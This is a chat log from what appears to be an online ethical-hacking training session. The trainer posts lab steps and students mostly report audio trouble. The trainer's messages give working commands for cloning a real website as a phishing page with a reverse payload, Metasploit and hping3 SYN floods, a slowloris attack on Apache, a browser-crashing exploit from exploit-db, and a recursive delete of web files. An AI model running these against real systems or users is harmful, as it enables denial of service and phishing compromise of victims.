@@ -1,0 +1,80 @@
+00:20:08	subhani shaik:	Good evening sir
+00:39:51	HS Trainer:	Practical:Hacking windows OS using phishing methodin terminalsudo setoolkit1272Enter the url to clone:https://www.5movierulz.pro/IP address or URL (www.ex.com) for the payload listener (LHOST) [192.168.0.178]:(hit enter)Enter the port for the reverse payload [443]: 2222Enter the payload number [1-3]: 3
+01:00:51	HS Trainer:	List of IT Security Magazines1. pentest magazine2. Hakin9 magazine3. Phrack4. hitb magazine5. 2600 magazinethehackernews.com
+01:01:22	Raghuveer Reddy:	Do we have any mobile app for hacker news updates and easy access
+01:08:19	sai karthik sastry guggilla:	voice is breaking
+01:08:25	subhani shaik:	Not able to hear your voice
+01:08:26	sai karthik sastry guggilla:	sir
+01:08:42	Mohammed Misbahuddin:	voice sir
+01:08:49	Mohammed Misbahuddin:	repeat it
+01:08:56	Satya praneetha Machanavajjula:	sir voice is breaking
+01:11:42	subhani shaik:	Voice is breaking
+01:13:54	Raghuveer Reddy:	Still voice breaking completely
+01:14:13	sai karthik sastry guggilla:	still it is breaking
+01:15:08	Mohammed Misbahuddin:	same here does everyone facing this or it me raghuver and sai karthik
+01:15:37	subhani shaik:	I'm also facing the same issue.
+01:15:47	Prateeksha Hugar:	sir not able to hear you at all, your voice is breaking
+01:16:13	HS Trainer:	my internet connectity is unstable
+01:16:23	HS Trainer:	we are restarting the router
+01:16:32	HS Trainer:	please bear for 5 to 6 minutes
+01:16:38	sai karthik sastry guggilla:	k sir
+01:21:22	sai karthik sastry guggilla:	yes
+01:21:24	Srividya Poshala:	yes
+01:21:28	Satya praneetha Machanavajjula:	yes
+01:21:29	Raghuveer Reddy:	Yes
+01:21:31	Prateeksha Hugar:	yes sir
+01:21:32	Dev Shankar:	yes
+01:21:34	Mohammed Misbahuddin:	yes
+01:21:51	Mohammed Misbahuddin:	sir repeat it from botnet
+01:21:59	sai karthik sastry guggilla:	yes sir
+01:41:30	sai karthik sastry guggilla:	sir your voice is bracking
+01:41:32	Dev Shankar:	sir ur voice is breaking
+01:41:35	Srividya Poshala:	cant hear u sir
+01:41:45	Prateeksha Hugar:	cannot hear you sir
+01:42:05	subhani shaik:	Again, we are facing the same issue.
+01:43:09	HS Trainer:	search synflood
+01:44:45	Prateeksha Hugar:	not able to hear you sir
+01:45:15	sai karthik sastry guggilla:	sir we can not hear you
+01:47:36	Deekshith A:	Dear students please wait for 2 minutes
+01:50:39	subhani shaik:	Yes
+01:50:39	sai karthik sastry guggilla:	better
+01:58:42	sai karthik sastry guggilla:	sir we will get any information from the packet
+02:00:09	sai karthik sastry guggilla:	k sir
+02:00:21	Raghuveer Reddy:	Even while running with wireshark, I am able to connect to target  machine
+02:00:45	HS Trainer:	Practical 1:DoS attack an any OS using syn flood attacksudo msfconsolesearch synflooduse auxiliary/dos/tcp/synfloodset RHOSTS targetipset RPORT targettcp portexploit
+02:03:57	Raghuveer Reddy:	So, it may not effect immediately.... Right?
+02:04:55	Mohammed Misbahuddin:	yes
+02:05:14	HS Trainer:	break for 10 minutes
+02:18:22	HS Trainer:	https://www.exploit-db.com/
+02:20:49	HS Trainer:	https://www.exploit-db.com/exploits/45257
+02:25:16	HS Trainer:	sudo cp index.html /var/www/html/
+02:26:07	HS Trainer:	sudo service apache2 start
+02:28:53	Mohammed Misbahuddin:	my system got hang
+02:29:12	Mohammed Misbahuddin:	🥲
+02:30:27	Raghuveer Reddy:	Entire browser got struck
+02:32:12	Raghuveer Reddy:	Yes
+02:32:16	subhani shaik:	We need to check firefox version too.
+02:32:24	Raghuveer Reddy:	Now, it reverted back to normal
+02:32:42	subhani shaik:	Thank you sir.
+02:35:25	HS Trainer:	sudo rm -rf /var/www/html/*.*
+02:36:15	Raghuveer Reddy:	Yes
+02:40:10	HS Trainer:	sudo nmap -p80,443 -sV -T4
+02:43:06	HS Trainer:	https://github.com/gkbrk/slowloris
+02:44:50	HS Trainer:	in terminal :git clone https://github.com/gkbrk/slowloris.git
+02:46:17	HS Trainer:	ls
+02:46:26	HS Trainer:	cd slowloris
+02:51:40	HS Trainer:	Practical 3:DoS attack on latest to oldest version of apache webserver using slowloris vulnerabilitysudo nmap -p80,443 -sV -T4 targetipin terminal :git clone https://github.com/gkbrk/slowloris.gitlscd slowlorisls sudo python3 slowloris.py targetip -p 80
+02:52:11	Sai Vignesh:	sir,for this practical any specific port should be open
+02:57:32	HS Trainer:	if the practical is over please let us know in chat
+02:59:18	Srividya Poshala:	YES
+03:05:10	HS Trainer:	sudo hping3 -c 10000 -d 120 -S -w 64 -p 22 --flood --rand-source targetip
+03:10:26	Mohammed Misbahuddin:	send todays only sir
+03:10:32	Srividya Poshala:	todays
+03:10:49	sai karthik sastry guggilla:	k sir
+03:10:56	Edison SJ:	Today’s fine sir
+03:10:56	subhani shaik:	Please send todays only
+03:10:57	sai karthik sastry guggilla:	any video
+03:10:57	HS Trainer:	Replying to "k sir"
+
+which one
+03:11:09	Raghuveer Reddy:	Send the one with best information
